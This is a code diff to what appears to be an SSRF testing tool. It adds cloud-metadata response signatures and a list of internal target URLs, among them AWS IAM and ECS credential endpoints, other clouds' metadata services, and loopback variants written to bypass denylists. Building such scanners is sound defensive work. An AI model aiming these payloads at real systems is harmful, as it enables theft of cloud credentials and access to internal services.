@@ -60,6 +60,15 @@ _METADATA_SIGNATURES: List[Tuple[str, str]] = [
     (r'computeMetadata/v1|"instance".*"serviceAccounts"', 'GCP compute metadata'),
     # Azure IMDS
     (r'"azEnvironment"|"vmId"\s*:\s*"[0-9a-f-]{36}"', 'Azure IMDS compute doc'),
+    # Alibaba Cloud ECS IMDS: unique RAM path, not an AWS substring.
+    (r'ram/security-credentials', 'Alibaba Cloud RAM creds (IMDS)'),
+    # DigitalOcean metadata v1.json
+    (r'"droplet_id"\s*:\s*\d+', 'DigitalOcean droplet metadata'),
+    # Oracle Cloud Infrastructure: OCID resource prefix is OCI-specific.
+    (r'"ocid1\.compartment\.oc\d', 'Oracle Cloud OCI metadata'),
+    # OpenStack Nova metadata: meta_data doc with public keys.
+    (r'"meta_data".*"public_keys"|"availability_zone".*"hostname"',
+     'OpenStack Nova metadata'),
 ]
 _INTERNAL_SIGNATURES: List[Tuple[str, str]] = [
     (r'"ApiVersion"\s*:\s*"[0-9.]+".*"Containers"', 'Docker Engine API'),
@@ -68,15 +77,44 @@ _INTERNAL_SIGNATURES: List[Tuple[str, str]] = [
     (r'<title>Redis', 'Redis (HTTP-smuggled banner)'),
 ]
 
-# Internal targets to point the vulnerable fetcher at.
+# Internal targets to point the vulnerable fetcher at. First group hits every
+# major cloud IMDS; second group varies loopback representation so a filter
+# that blocks the canonical 127.0.0.1 / localhost string still gets probed.
+# All URLs are kept out of _METADATA_SIGNATURES / _INTERNAL_SIGNATURES so
+# reflection-stripping cannot accidentally wipe a signature match.
 _SSRF_URLS = [
+    # AWS IMDSv1/v2 + instance-identity doc
     "http://169.254.169.254/latest/meta-data/",
     "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
     "http://169.254.169.254/latest/dynamic/instance-identity/document",
+    # ECS Task-role creds (containerised AWS workloads)
+    "http://169.254.170.2/v2/credentials/",
+    # GCP compute metadata
     "http://metadata.google.internal/computeMetadata/v1/?recursive=true",
-    "http://169.254.169.254/metadata/instance?api-version=2021-02-01",  # Azure
+    # Azure IMDS: canonical + alternate IP
+    "http://169.254.169.254/metadata/instance?api-version=2021-02-01",
+    "http://168.63.129.16/metadata/instance?api-version=2021-02-01",
+    # Alibaba Cloud ECS
+    "http://100.100.100.200/latest/meta-data/",
+    # Oracle Cloud Infrastructure
+    "http://169.254.169.254/opc/v1/instance/",
+    # DigitalOcean / OpenStack
+    "http://169.254.169.254/metadata/v1.json",
+    "http://169.254.169.254/openstack/latest/meta_data.json",
+    # Loopback — canonical forms
     "http://127.0.0.1/",
     "http://localhost/",
+    # Loopback — denylist bypass variants (ssrf.md "Alternate IP Representations"):
+    # shortened dotted, decimal, hex, octal, IPv6 loopback and schema confusion.
+    # Each can pass a filter the canonical form cannot.
+    "http://127.1/",
+    "http://2130706433/",
+    "http://0x7f.0.0.1/",
+    "http://0177.0.0.1/",
+    "http://[::1]/",
+    "http://[::ffff:127.0.0.1]/",
+    "http://LoCaLhOsT/",
+    "http:////localhost/",
 ]
 
 
